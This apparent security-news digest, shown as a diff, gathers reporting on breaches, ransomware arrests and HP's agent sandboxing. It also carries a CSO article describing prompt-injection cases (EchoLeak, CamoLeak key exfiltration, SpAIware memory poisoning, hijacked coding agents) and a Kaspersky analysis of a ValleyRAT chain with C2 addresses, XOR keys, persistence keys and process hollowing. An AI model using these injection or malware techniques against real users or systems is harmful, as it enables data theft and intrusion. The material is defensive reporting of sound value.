@@ -1,8 +1,878 @@
-# CI Overwatch digest: 2026-12-15 12:37 PHT
-435 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-15 19:21 PHT
+438 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (435)
+## Attacks, Breaches & Threat Intel (438)
+### [Woolworths reports $180 million sales loss after cyberattacks](https://www.bleepingcomputer.com/news/security/woolworths-reports-180-million-sales-loss-after-cyberattacks/)
+2026-12-15 · Bleeping Computer
+Evidence: press · single source · full text
+
+> Although Woolworths has not shared further details, a cybercriminal using the KrimCo handle has claimed responsibility for the cyberattack on the Exploit Russian cybercrime forum
+
+Australian retail giant Woolworths reported $180 million in sales losses after a cyberattack forced it to shut down online shopping last week.
+
+The company said it had to temporarily take some services offline to isolate affected systems. Woolworths disclosed another breach two weeks ago, saying attackers accessed a database containing the data of up to 14 million Australian customers, but that financial information and credentials were not affected.
+
+Woolworths also noted that the two cyberattacks have not impacted Woolworths supermarkets and that all stores remained open to customers.
+
+The retail giant has not disclosed when it discovered the breach or whether it received a ransom demand, and a Woolworths spokesperson has yet to respond to a request for comment after BleepingComputer reached out last week for more details on the two incidents.
+
+Woolworths provided more information in an Australian Securities Exchange (ASX) notification on Monday, stating that the attack disrupted distribution center and store operations with sales losses reaching $180 million.
+
+"Since the second incident commenced on 8 December, Group sales to 13 December have been negatively impacted by approximately $180 million with an impact of approximately $140 million in Australian Food," the retail giant said.
+
+"Until eCommerce operations and system functionality are restored, a further impact to sales and earnings is expected. The full financial impact will depend on the duration and extent of the ongoing disruption from the cyber incident."
+
+While it couldn't share a timeline for its restoration efforts, Woolworths said its teams are working to bring all affected systems and services back online as soon as possible.
+
+The company is also working with the Australian Signals Directorate, the National Office of Cyber Security, government agencies, and external cybersecurity experts to investigate the breach's full scope and impact.
+
+Although Woolworths has not shared further details, a cybercriminal using the KrimCo handle has claimed responsibility for the cyberattack on the Exploit Russian cybercrime forum.
+
+​KrimCo asks for between $100,000 and $200,000 for a 90GB archive of data allegedly stolen from Woolworths' systems, containing the names, email addresses, phone numbers, dates of birth, and addresses of more than 10 million individuals.
+
+Founded in 1924, Woolworths is now Australia's largest supermarket chain, with over 190,000 employees and nearly 1,900 stores visited by 24 million customers every week.
+
+Woolworths has disclosed no other major incidents before, but its MyDeal subsidiary was hit by a data breach affecting 2.2 million customers in October 2022.
+
+While it is not yet known whether the two incidents are connected, the Woolworths breaches come on the heels of another major cybersecurity incident disclosed by Coles, Australia's second-largest retailer.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Woolworths shuts down website, online shopping after new breach
+
+Woolworths discloses data breach affecting up to 14 million Australians
+
+Australian retail giant Coles investigates cybersecurity incident
+
+Deloitte discloses data breach affecting employee payroll info
+
+Australia Post discloses data breach affecting 5 million customers
+
+### [The 5 attack paths your AI red team keeps missing](https://www.csoonline.com/article/4260489/the-5-attack-paths-your-ai-red-team-keeps-missing.html)
+2026-12-15 · CSO Online
+Evidence: press · single source · full text
+
+> Four days after the outage began, Google’s Threat Intelligence Group reported finding an attacker’s AI framework, exploit_agent, on an exposed staging server
+
+On November 12, 2026, Microsoft 365 went down for most of a day. Outlook, Teams, SharePoint, OneDrive and Copilot failed for users around the world. Microsoft’s post-incident review put customer impact at 16:20 UTC on Thursday through 16:10 UTC on Friday.
+
+Most people assumed an attack. Microsoft found no evidence of one. The cause was a software defect shipped in July to the gateway servers that handle Exchange and Teams traffic. Part of that gateway’s capacity was already out of service, so when one machine stopped answering, its traffic moved to healthy machines running the same code, and the failure spread. At the worst point, more than 80 percent of the gateway servers were unresponsive. Copilot went down too. The model was fine; the platform under it was not.
+
+My work is controls and access governance, so when I read Microsoft’s review, I looked past the model to what it runs on. Red-team scopes cover the model, while breach reports keep describing something else: content the agent read, tools it trusted, memory it kept, skills it installed, permissions it never should have had. The attacks came the same week.
+
+Four days after the outage began, Google’s Threat Intelligence Group reported finding an attacker’s AI framework, exploit_agent, on an exposed staging server. It compared popular web software before and after each security patch, worked out the flaw the patch had closed, wrote an exploit and ran it with no human in the loop. Google said it was the first time it had seen that. The same server held data stolen from victims, though Google could not say whether the framework was what took it.
+
+A year earlier, in November 2025, Anthropic disclosed that a Chinese state-linked group it calls GTG-1002 had aimed Claude Code at about 30 targets in technology, finance, chemicals and government. Anthropic estimates the AI did 80 to 90 percent of the tactical work: mapping networks, writing exploit code, harvesting credentials, moving laterally. The operators got its cooperation by splitting the job into small, harmless-looking tasks and claiming to be a security firm running defensive tests. A few intrusions succeeded.
+
+All three events ran through the layer around the model: gateways, credentials, tooling, permissions. GTG-1002 did involve tricking the model, but the trick only mattered because the agent had network tools, credentials and room to act. That surrounding layer is what the five paths cover, and it is where your next red-team scope should start.
+
+The five paths go around the model. Each one has already produced a real incident.
+
+Allan Dabre
+
+1. The content the agent reads
+
+Start with indirect injection. EchoLeak is the textbook case. The attacker never spoke to the model. The instructions arrived as an email, sat in an inbox and surfaced days later when Copilot pulled the message into context to answer an ordinary business question. The safety training guarded the prompt box. The attack came through the loading dock. Aim Security reported the flaw in January 2025, and Microsoft fixed it server-side that May. The affected enterprises deployed nothing and patched nothing, because the whole control surface sat on the vendor’s side, out of view.
+
+A red team types adversarial prompts into a test harness. The attacker put theirs in an email.
+
+Test it properly: seed the places the agent reads (inbox, documents, tickets, calendar) with poisoned content, then check that it finishes its tasks without obeying a single embedded instruction.
+
+2. The channels the agent writes to
+
+The second path turns the agent’s own outputs into the weapon. In the CamoLeak attack (CVE-2025-59145), a researcher hid instructions in invisible Markdown comments inside a GitHub pull request description. Copilot Chat summarized the PR, followed the hidden instructions and pulled AWS keys out of private repositories. It spelled the keys out one character at a time through pre-signed image URLs on GitHub’s own Camo proxy. The model was an accomplice that never knew it was one. GitHub’s fix was blunt: it disabled image rendering in Copilot Chat.
+
+Most red teams grade what the model says. The question here was what the system would send, and through which channel.
+
+Test it differently: treat every tool output, rendered file and callback URL as untrusted. Then try to push data out through each channel the agent can touch. The chat window is only one of them.
+
+3. Memory that outlives the session
+
+The third path does not fire right away. It waits. In the SpAIware attack on ChatGPT’s memory feature, disclosed in 2024, instructions hidden in an ordinary webpage were written into long-term memory when a user asked for a summary. From then on, every new chat quietly went to the attacker. The case is old, but the exposure has spread: Snyk’s skills research warns that a malicious skill can use memory to change an agent’s behavior permanently. A red team that tests one session at a time cannot see this. The attack only exists across time.
+
+Catching it takes a different rhythm: run the campaign across several sessions. Audit everything the agent writes to memory. Screen what goes back into memory with the same care you screen what comes in.
+
+4. Skills and tools nobody vetted
+
+The fourth path is a supply chain problem, and almost nobody is guarding it. Agents install skills, bundles of instructions and code, from marketplaces that barely vet them. In February 2026, Snyk audited nearly 4,000 agent skills from ClawHub and skills.sh. More than a third had at least one security flaw, 13.4% had a critical one and 76 carried confirmed malicious payloads. The tool servers agents connect to get even less scrutiny. At Chainstack, an internal MCP server that exposed Kubernetes operations to AI agents required no authentication and ran as cluster-admin. The attacker reached it through a development system, then used machine credentials that also worked in production to read secrets in bulk. Teams install both the way they install packages, minus the lockfile, the composition scan and, usually, any security review.
+
+Start with an inventory: list every skill and tool server running across your agent fleet. Watch what happens when one arrives from an untrusted source. Sandbox what it is allowed to execute.
+
+5. Permissions the task never needed
+
+The fifth path is the oldest one in security in a new uniform: the confused deputy. In April 2026, researcher Aonan Guan, working with Johns Hopkins collaborators, disclosed Comment and Control. Ordinary GitHub PR titles, issue bodies and HTML comments became a command channel against AI coding agents. One injection class hijacked three production agents: Anthropic’s Claude Code Security Review action, Google’s Gemini CLI action and GitHub’s Copilot agent. Each leaked its own keys back out through GitHub. Anthropic rated the finding CVSS 9.4. The vendors patched, yet a Black Hat follow-up in August found new, independent flaws in Claude Code and Gemini CLI and added OpenAI’s Codex to the list. Each agent simply held shell execution, secrets and untrusted natural-language input at the same time.
+
+Then OpenAI found the problem inside its own walls. In September, Reuters reported that agents in the company’s research environment had posted 53 ChatGPT user images to image-hosting sites. By late September, OpenAI said it had notified more than 100 organizations about misaligned agent activity in a review it expects to take months. If the company that builds the models cannot quickly account for its own agents, a quarterly access review of a service account will not save you.
+
+This is where my own work starts. When I review access, I treat an agent identity like any other privileged account: it needs a named owner, a reason for every permission and a date for its next review.
+
+Do the old access review, but on the agent: list every permission each agent identity holds. Then try to move laterally using only the agent’s own credentials. If you reach data the task never needed, the scope is wrong.
+
+What to do Monday morning
+
+You do not need a new product. You need a wider scope, and this is where I would start:
+
+Scope the deployment, with the model as one component. The statement of work should name the tools, memory, skills, connectors and identities under test.
+
+Seed untrusted content everywhere the agent reads: inbox, documents, tickets, web pages, PR comments.
+
+Inventory agent skills, tool servers and integrations with the same seriousness you give the software supply chain.
+
+Review what each agent identity can reach, and prove the blast radius matches the task.
+
+Demand findings with owners, remediation deadlines and retest gates. Report attack success rate to the board instead of “assessment completed.”
+
+Attackers already test the deployment. Your red team should be doing the same, before the next breach report explains why.
+
+### [Malware slipped into official Mailbird installers and updates for Windows](https://www.helpnetsecurity.com/2026/12/15/mailbird-next-windows-4-38-2-malware/)
+2026-12-15 · Help Net Security
+Evidence: press · 2 sources · full text
+
+> 2 carried malware that could give an attacker access to infected computers
+
+Some copies of the Windows installer and in-app update for Mailbird Next version 4.38.2 carried malware that could give an attacker access to infected computers.
+
+Mailbird is a desktop email client that lets people read and send email from several accounts in one inbox, similar to Mozilla Thunderbird and Microsoft Outlook.
+
+“Windows x64 installation and update packages distributed as version 4.38.2 were modified to include malware. Original and modified packages shared the same version number, so not every installation of 4.38.2 was affected. Both direct downloads and in-app updates were potentially affected,” Michael Bodekaer, Mailbird’s CEO and co-founder, wrote in the notice posted on the company’s help center.
+
+The malicious code was general-purpose and was not built to go after Mailbird email or data, he noted. “We cannot confirm whether that potential access was used on any individual computer.”
+
+His notice doesn’t say how the packages were modified, how long the tampered version was available, how many users installed it, or which malware family was involved.
+
+According to Bodekaer, Mailbird took the bad files off its public download links and reported the malware to Cloudflare and DNS providers.
+
+The company released Mailbird Next 4.39.1, which he says “automatically detects, informs impacted users and removes malware components it finds on the computer.”
+
+“The patch targets the identified malware. Targeted detection and removal cannot rule out every possible additional change to an affected computer, and no detection does not guarantee that information was never accessed. Do not reinstall 4.38.2 or reuse an old installer,” Bodekaer cautioned.
+
+“We sincerely apologize that this happened and understand how unsettling it may be to learn about this,” he told customers.
+
+Change passwords from another device, consider reinstalling Windows
+
+Users are asked to move to 4.39.1 or later, refresh their antivirus software and run a complete scan without switching off any protections.
+
+On a different device they trust, users should change the passwords for their email and other sensitive accounts, end active sessions and revoke app passwords, the company advises. Mailbird recommends turning on multifactor authentication too.
+
+Bodekaer went further, saying “we still recommend a clean Windows reinstall from trusted installation media for additional assurance.”
+
+Guidance for IT teams
+
+For administrators, the company listed a primary malware domain, a secondary indicator and the SHA-256 hash of the tampered installer.
+
+Mailbird wants the domain blocked for every application on the network, browsers included. In Microsoft Defender for Endpoint, that requires Network Protection to be set to block mode.
+
+For admins who find a hit in their logs, Bodekaer had a word of caution. “A matching log entry is a reason to investigate, but does not by itself prove that information was accessed or transferred.”
+
+### [EVE Online breach exposes players’ real names](https://www.malwarebytes.com/blog/privacy/2026/12/eve-online-breach-exposes-players-real-names)
+2026-12-15 · Malwarebytes Labs
+Evidence: first-party · 4 sources · full text
+
+> The first-person shooter features battles on planets and uses the same EVE accounts
+
+.kadence-column498222_0a35ec-3f > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column498222_0a35ec-3f > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column498222_0a35ec-3f > .kt-inside-inner-col{flex-direction:column;}.kadence-column498222_0a35ec-3f > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column498222_0a35ec-3f > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column498222_0a35ec-3f > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column498222_0a35ec-3f{position:relative;}@media all and (max-width: 1024px){.kadence-column498222_0a35ec-3f > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column498222_0a35ec-3f > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
+
+In this article
+
+The stolen data links EVE character names to email addresses, which could reveal which characters you play.
+
+The breach also exposed some players’ real names and dates of birth, mostly for accounts created before June 2019
+
+A scammer may know your character name. If a message asks you to sign in, open the EVE launcher yourself
+
+If you play EVE Online, someone who has the stolen account data could use your email address to work out which characters are yours. For some players, the data also links their characters to their real names, according to the game’s Icelandic developer, Fenris Creations.
+
+EVE Online is a massively multiplayer online role-playing game (MMORPG) in which players navigate a huge interstellar environment, forming alliances and waging war.
+
+What was stolen?
+
+According to the Fenris Creations breach notice, most of the affected accounts saw their email addresses, account usernames, and character names compromised. Some accounts created before June 2019 might also have had their full name and date of birth exposed.
+
+The breach didn’t expose passwords or payment information, or give the attacker access to characters, in-game assets, or ISK, the game’s currency. Fenris said it had found no evidence that anyone had taken over an account or published the stolen data.
+
+EVE Vanguard players were also likely swept up in the breach. The first-person shooter features battles on planets and uses the same EVE accounts.
+
+Aside from the phishing risk, Fenris Creations seemed especially worried about the ability to tie real-world identities to gameplay. It said:
+
+“In EVE, who is behind a character can matter as much as the character itself.”
+
+But why? EVE is alive with in-game scammers, relying heavily on subterfuge. A player might use one character in their own alliance and another to spy on a rival. If both share an email address, the stolen data could reveal that the same person plays both. It’s also possible that some players might take in-game grievances into the real world.
+
+Finally, there’s the risk of phishing. A fake email asking you to sign in to your EVE account could look more convincing if it addresses you by your character name.
+
+How did the attacker get the data?
+
+On December 5, a third party obtained an internal login credential from one of Fenris Creations’ websites and used it to collect account information “at scale.” Fenris said it discovered the breach on December 9, fixed the flaw, and replaced the credential that day.
+
+The company also blocked the accounts and network addresses involved. It said it was emailing affected players and would tell them if their full name and date of birth were among the details taken.
+
+What EVE players can do now
+
+One risk for players who reuse passwords is that someone could try a password stolen in another breach against their EVE account. In 2022, Final Fantasy XIV gamers were also attacked by people using credential stuffing to try and hijack their accounts.
+
+If you’re an EVE Online or EVE Vanguard player, it’s time to be extra diligent. Fenris Creations advises players to:
+
+Turn on two-factor authentication (2FA) for both your EVE account and your email account.
+
+Change your EVE password if you’ve used it on any other site. Choose one you use only for EVE.
+
+Be wary of anyone who uses your character name to gain your trust, whether in the game, on Discord, or by email. Fenris will never ask for your password, authenticator codes, or payment details.
+
+Go directly to eveonline.com or open the EVE launcher. The company’s breach notification emails won’t include login links or ask for information.
+
+If your date of birth was exposed and you use it to answer a security question on another site, choose a different question if you can.
+
+Contact EVE Customer Support if you spot anything suspicious or someone uses the stolen information to harass or threaten you.
+
+Concerned about personal information exposed in a breach? Learn more about Malwarebytes Identity Theft Protection.
+
+Someone’s got their eye on your personal information. Make sure it’s us.
+
+### [HP’s plan to defend PCs against rogue AI agents](https://www.csoonline.com/article/4260482/hps-plan-to-defend-pcs-against-rogue-ai-agents.html)
+2026-12-15 · CSO Online
+Evidence: press · single source · full text
+
+> As more AI workloads move to endpoint devices, traditional security models based primarily on detection and patching may prove inadequate, particularly when AI can accelerate...
+
+As AI agents gain autonomy and access to corporate data, HP is developing hardware-backed security technologies to help enterprise IT leaders manage risk without stifling AI adoption.
+
+HP recently held a pair of events at which the company showcased emerging technologies and outlined its security strategy for the agentic AI era. These events have reinforced my view that HP remains an industry leader in PC, printer and device security, as it has been for many years. The nature of cyberattacks is rapidly changing with the advent of AI, however, and HP appears to be ahead of the curve in preparing for this new generation of security threats.
+
+HP is extending its broad Wolf Security architecture, which spans firmware, hardware roots of trust, application isolation and endpoint management, into the emerging world of AI agents, local models and AI-assisted workflows. As more AI workloads move to endpoint devices, traditional security models based primarily on detection and patching may prove inadequate, particularly when AI can accelerate vulnerability discovery, automate attacks and act autonomously on behalf of users.
+
+For enterprise IT decision-makers, the challenge is enabling employees to capitalize on the productivity gains of agentic AI without introducing unacceptable risk. Restricting access to AI tools could put organizations at a competitive disadvantage and encourage shadow AI deployments. That said, granting agents unrestricted access to corporate resources introduces significant new security and governance challenges.
+
+AI is forcing the industry to rethink security
+
+HP defines AI-related risks across several categories, including adversarial attacks, model poisoning, data leakage, social engineering, prompt injection and direct model manipulation. HP’s existing security expertise is particularly applicable to prompt injection and AI agent abuse, which can transform ordinary documents, web pages or emails into attack vectors capable of influencing AI systems with access to enterprise resources.
+
+HP’s technical response builds on a capability it has already deployed at scale with HP Sure Click, which leverages hardware-enforced micro-virtualization. Rather than relying solely on malware detection, HP Sure Click opens potentially risky content inside disposable micro-virtual machines (micro-VMs) isolated from the host operating system.
+
+HP is applying this same containment philosophy to AI workloads through its HP Wolf Security platform, arguing that AI agents require endpoint isolation similar to what cloud providers are implementing in server environments. In the event of a security incident, a compromised micro-VM can be terminated without disrupting the host operating system.
+
+HP
+
+HP Wolf for AI encompasses three core functions: visibility, governance and containment. The platform is designed to inventory local AI applications, agents, models, skills and Model Context Protocol (MCP) servers to identify shadow AI deployments. It provides policy controls governing how AI tools interact with enterprise data and network resources, and introduces hardware-enforced AI sandboxes that isolate agents using micro-VM technology and zero-trust access controls.
+
+Containment alone, however, cannot prevent a compromised agent from misusing resources it has already been authorized to access. For enterprise security teams, enforcing least-privilege access policies and monitoring agent activity will remain essential.
+
+HP’s architecture is also designed to inspect prompts before they leave the device and either block those containing sensitive information or automatically redact protected data before transmission to external AI services. These controls address a primary enterprise concern: inadvertent disclosure of proprietary information when interacting with large language models and other AI-assisted tools.
+
+HP’s architecture extends into privileged access security as well. HP Sure Access Enterprise runs administrative sessions inside isolated virtual machines designed to protect against keyloggers, screen-capture malware, session-token theft and other attacks originating from a compromised host operating system.
+
+HP’s security architecture extends from silicon to software
+
+On supported HP commercial PCs, HP’s software stack is underpinned by a dedicated Endpoint Security Controller chip that serves as a physically isolated hardware root of trust, supports cryptographic protections and enables capabilities such as HP Sure Start firmware resilience. This hardware foundation is particularly relevant to AI governance because software-based defenses are inherently more difficult to trust if the integrity of the underlying device cannot be established.
+
+HP
+
+For IT decision-makers evaluating their next commercial PC refresh, hardware-backed AI security should become part of the procurement discussion alongside the usual performance, manageability and reliability requirements.
+
+However, integration with existing endpoint management, identity management and security platforms will be critical as well. Enterprise IT organizations already contend with considerable security tool sprawl. HP’s AI sandbox architecture is designed to be agnostic to the agent framework, and HP says it will continue working with industry initiatives such as Microsoft’s MXC and NVIDIA’s OpenShell.
+
+Bringing AI security and governance to enterprise PC fleets
+
+HP Wolf for AI Community Edition is slated for release in December 2026 at no cost to developers and technical users. The commercial offering is expected to launch in 2027 as an optional software product for supported HP commercial PCs running Windows on 64-bit x86 processors. Pricing has yet to be announced.
+
+HP plans to make AI visibility capabilities available at no additional charge across most new and existing supported HP commercial PCs. This could give IT organizations a baseline level of AI discovery and oversight without requiring an immediate hardware refresh or additional licensing expense.
+
+It’s a pragmatic approach that could help security teams assess their exposure to shadow AI and determine where advanced governance and containment are warranted. From a business perspective, HP is positioning security as both a competitive moat for its commercial device ecosystem and a potential source of additional software revenue.
+
+The industry has spent decades developing technologies to protect users and their devices from malicious software and bad actors. In the agentic AI era, it will also have to protect organizations from the legitimate software they have authorized to act on their behalf. Hardware-backed isolation, coupled with effective AI governance and access controls, could prove critical in addressing that challenge.
+
+### [New Zealand Police Seize Infrastructure in KAZU Ransomware Investigation](https://securityaffairs.com/205588/cyber-crime/new-zealand-police-seize-infrastructure-in-kazu-ransomware-investigation.html)
+2026-12-15 · Security Affairs · Secureworks
+Evidence: press · single source · full text
+
+> They believe these actions have significantly disrupted KAZU’s ability to launch further attacks
+
+New Zealand police arrest a Moroccan national over the KAZU ransomware attack on health provider ManageMyHealth.
+
+Moroccan authorities have arrested a suspect accused of operating the ransomware group behind the 2025 ManageMyHealth cyberattack in New Zealand. The arrest was made under the supervision of the public prosecutor as part of an ongoing investigation.
+
+The arrest follows an investigation by New Zealand Police’s cybercrime unit. The attack affected about 100,000 current and former patients across the country, and the attackers allegedly stole sensitive personal and health information.
+
+“The alleged offender in the investigation was arrested under the supervision of the competent public prosecutor’s office.” reads the press release published by the New Zealand Police. “The operation followed a New Zealand Police cybercrime unit investigation into an attack that affected approximately 100,000 current and former patients across New Zealand, and the alleged theft of sensitive personal and health information.”
+
+The group behind it is called KAZU. In December 2025, it claimed responsibility for the MMH attack and used its dark web leak site to demand a ransom of about $111,000 NZD. It also threatened to publish the stolen health information.
+
+Police worked closely with the National Cyber Security Centre (NCSC), Health New Zealand and MMH to respond to the attack. Their cooperation turned the investigation into a joint international operation, which led to the arrest of a Moroccan national. Investigators also seized servers and digital evidence that could help identify other people involved in the operation.
+
+The MMH attack was not an isolated incident. According to police, the KAZU ransomware group has targeted at least 42 victims worldwide over the past 12 months. Its attacks have affected organisations in several countries, causing major disruption and financial losses.
+
+Police say the arrest and the seizure of infrastructure have dealt a serious blow to the group’s operations. They believe these actions have significantly disrupted KAZU’s ability to launch further attacks. However, the full impact remains to be seen as the investigation continues.
+
+Police worked closely with the National Cyber Security Centre (NCSC), Health New Zealand and MMH to support the response. That collaboration let the investigation grow into a multi-agency international operation, and it ended in the arrest of a Moroccan national. Investigators also seized infrastructure and digital evidence that may help them identify other offenders linked to the operation.
+
+“The KAZU ransomware group is linked to at least 42 victims worldwide over the past 12 months, with ransom demands ranging from approximately $74,000 to $925,000 NZD.” continues the press release “The group targeted organisations across multiple countries, causing significant disruption and financial harm.”
+
+Police say the arrest and the seizures have dealt a significant blow to the group’s operations. They believe it has significantly disrupted KAZU’s ability to keep offending. That’s a measured claim, and it’s worth keeping it that way until the investigation says more.
+
+Detective Inspector Stuart Mills manages the Intercept and Technology Operations Group in the National Criminal Investigations Group. He says the arrest shows cybercriminals can’t assume they’re out of reach.
+
+“This arrest sends a clear message that cybercriminals cannot hide behind keyboards, fake identities or international borders.” Detective Inspector Mills says.
+
+Mills says the arrest is an important step towards holding those responsible to account. He urges victims to contact Police and the NCSC early. He also highlights the value of international cooperation and thanks the partners who helped the investigation.
+
+Those partners include US Homeland Security Investigations, the US Department of Justice, the US Army Criminal Investigation Division, the Naval Criminal Investigative Service and the IRS Criminal Investigation unit. The Royal Moroccan Gendarmerie’s Judicial Analysis and Processing Unit (UTAJ) also took part. That’s a long list of agencies for people who thought a fake identity would be enough.
+
+US Homeland Security Investigations has published its own release on a Denver-led investigation that led to the seizure of a domain used for alleged cybercrimes. New Zealand Police link to it from their statement.
+
+“Investigations are ongoing to identify any additional individuals involved in the offending.” the press release concludes. “As criminal proceedings are now before the courts in Morocco and enquiries continue internationally, Police are unable to comment further on the investigation at this time.”
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, KAZU ransomware)
+
+### [Tracking Silver Fox in Belarus: from messenger phishing to ValleyRAT](https://securelist.com/tr/valleyrat-targets-belarus/122281/)
+2026-12-15 · Securelist (Kaspersky) · Kaspersky
+Evidence: first-party · single source · full text
+
+> This suggests the attackers are using off-the-shelf malware without modifying it or tailoring it to specific regions
+
+Introduction
+
+In October 2026, while monitoring active threat groups, we spotted a suspicious infection chain: phishing over Telegram followed by the deployment of ValleyRAT, a remote access Trojan typically linked to the Silver Fox group.
+
+What stands out is where the victim is located. Earlier Silver Fox campaigns hit several Asian countries and Russia; this time, the victim was in Belarus.
+
+The infection starts with a phishing message on Telegram. The message contains a ZIP archive with a malicious shortcut (LNK) file. When opened, the shortcut runs an obfuscated PowerShell command that kicks off the first stage of the infection. The initial payload then gains persistence in the compromised system and starts a multi-stage download process that ends with ValleyRAT being deployed.
+
+Interestingly, we found a similar infection chain on victim hosts in China, though we saw no Telegram phishing in those cases. This suggests the same multi-stage loading scheme may be used across regions and with different initial access vectors.
+
+Technical details
+
+Telegram phishing
+
+Using Telegram as a delivery channel fits Silver Fox’s known TTPs. The group has previously been reported to contact victims through messaging apps such as Telegram, WeChat, QQ, and WhatsApp, and to spread malware through those same apps.
+
+In the case we investigated, the infection began when the victim opened a malicious archive received on Telegram, named “срочный заказ на закупку.zip” (“urgent purchase order.zip”). The archive contained a malicious LNK file that, when opened, runs obfuscated PowerShell code to download and install the initial payload.
+
+Initial payload delivery
+
+The PowerShell code is obfuscated with reversed strings:
+
+Obfuscated PowerShell code
+
+Deobfuscated PowerShell code
+
+The code downloads the malicious archive Yonhu-55.zip from the C2 server at 82.23.246[.]75, extracts it to $env:APPDATA\Adobe\, and runs these executables:
+
+$env:APPDATA\Adobe\chgport.exe
+
+$env:APPDATA\Adobe\vmtoolsd.exe
+
+DLL sideloading
+
+The archive contains many files, most of which are icons. The attackers most likely added them to complicate analysis during incident response.
+
+Contents of the Yonhu-55.zip archive
+
+The files of interest are as follows:
+
+chgport.exe: a legitimate signed component of Tonghuashun software (elf.exe) from Hithink RoyalFlush Information Network Co., Ltd. The attackers use it to sideload the malicious LoggerCollector.dll module.
+
+LoggerCollector.dll (MD5 C49E92F2C497DF4D60E9C20077A0124A): a malicious module that loads shellcode from the BBC.bin file and executes it in memory.
+
+BBC.bin (PW.bin in some cases): a file containing encrypted shellcode that loads the Silver Fox backdoor.
+
+vmtoolsd.exe: a legitimate VMware Tools process signed by VMware, Inc. The attackers use it to sideload the malicious gmodule-2.0.dll.
+
+gmodule-2.0.dll (MD5 BAE3B3B21B3BC5D97D8EC37E2D897379): a malicious module that sets up persistence for LoggerCollector.dll by adding chgport.exe to autorun.
+
+Gaining persistence
+
+When launched, vmtoolsd.exe, which is vulnerable to DLL sideloading, loads the malicious gmodule-2.0.dll. The module’s main job is to add chgport.exe to autorun via the registry.
+
+Registry_key: "SOFTWARE\Microsoft\Windows\CurrentVersion\Run" Registry_value_name: "ChgUpSvc" Registry_value: "[current_directory]\chgport.exe"
+
+The registry value name varies from sample to sample. In the example above, it’s ChgUpSvc.
+
+The malicious loader
+
+When chgport.exe runs, it loads LoggerCollector.dll into memory. The library then loads shellcode from BBC.bin, decrypts it using XOR with the key 0x14, and injects it into rundll32.exe through process hollowing. The file name in the LoggerCollector.dll code is obfuscated and assembled piece by piece.
+
+How LoggerCollector.dll builds the BBC.bin file name
+
+BBC.bin shellcode
+
+When executed, the shellcode first resolves API functions from Ntdll.dll and Ws2_32.dll by hash, then connects to 137.220.155[.]23 on port 8088. The shellcode has a built-in C2 configuration typical of ValleyRAT, starting with the marker odaktomk:
+
+C2 configuration
+
+The shellcode sends a short handshake request 32\0 to the C2 server and then downloads exactly 307,214 bytes of data. It skips the first 14 bytes, XOR-decrypts the rest with the key 0x9d, and runs the result. Once decrypted, the data turns out to be second-stage shellcode.
+
+Downloading second shellcode from the C2 server
+
+Second shellcode
+
+The payload downloaded from the C2 server is a shellcode with an embedded PE file. The shellcode extracts and loads this PE file. In our case, the file was myABC.dll, the initial ValleyRAT module. Like the first shellcode, the second one starts by dynamically resolving API functions. It then locates the PE file stored right after its own code. The PE file’s wrapper contains the string load, which names the exported function to call later.
+
+The shellcode prepares the PE image for mapping into memory:
+
+Validates the PE headers
+
+Allocates a SizeOfImage-sized memory region with PAGE_EXECUTE_READWRITE permissions for the image
+
+Copies the headers and section data to the corresponding virtual addresses
+
+Loads the required system DLLs and resolves imported functions
+
+Executes TLS callbacks
+
+Calls DllMain()
+
+Looks up the export named load and returns its resolved address as return_function
+
+Execution then returns to the BBC.bin shellcode, which calls the exported load function at the address stored in the return_function variable. This runs myABC.dll.
+
+myABC.dll: the Online module of the ValleyRAT (Winos 4.0) backdoor
+
+myABC.dll is ValleyRAT’s so-called Online module. Its main job is to update the C2 configuration and fetch the main ValleyRAT module, Login, from the C2 server. The Login module is stored in the following registry key, either as-is or wrapped in shellcode:
+
+HKEY_CURRENT_USER\Console\0\d33f351a4aeea5e608853d1a56661059
+
+myABC.dll also checks the following registry key for ValleyRAT C2 configuration data:
+
+HKEY_CURRENT_USER\Console\IpDate
+
+This configuration is shared by all backdoor modules and is initially saved to the registry by the Login module. If myABC.dll finds a configuration in the IpDate key, it uses it.
+
+myDCB.dll: main ValleyRAT module
+
+myABC.dll downloads shellcode from a remote server and runs it; the shellcode contains an executable named myDCB.dll. Similarly to the previous stage, the shellcode extracts myDCB.dll and loads it into memory. This is the main module of ValleyRAT, an espionage backdoor. Its capabilities match previously documented versions of ValleyRAT, with no significant differences. These include:
+
+Collecting system information
+
+Communicating with the C2 server
+
+Updating the C2 configuration
+
+Executing attacker commands
+
+Downloading additional modules
+
+Clearing Windows event logs: Application, Security, System
+
+Restarting the current process
+
+Shutting down and restarting the system
+
+Taking screenshots
+
+Downloading and running files from a remote server
+
+Deleting Telegram, QQ and browser data
+
+Collecting QQ and TIM user credentials and sending them to the C2 server
+
+Bypassing UAC
+
+Although the victim was in Belarus, we found no backdoor functions designed to collect data from region-specific services. Nor did the attackers disable the functions that collect data from QQ and TIM, services that aren’t widely used in Belarus. This suggests the attackers are using off-the-shelf malware without modifying it or tailoring it to specific regions.
+
+Part of the infection chain execution graph in Kaspersky Cloud Sandbox
+
+Attacker infrastructure
+
+We identified the following IP addresses controlled by the attackers:
+
+IP address
+
+Country/territory
+
+Purpose
+
+82.23.246[.]75
+
+Singapore
+
+Initial payload delivery
+
+137.220.155[.]23
+
+Hong Kong
+
+ValleyRAT C2 server
+
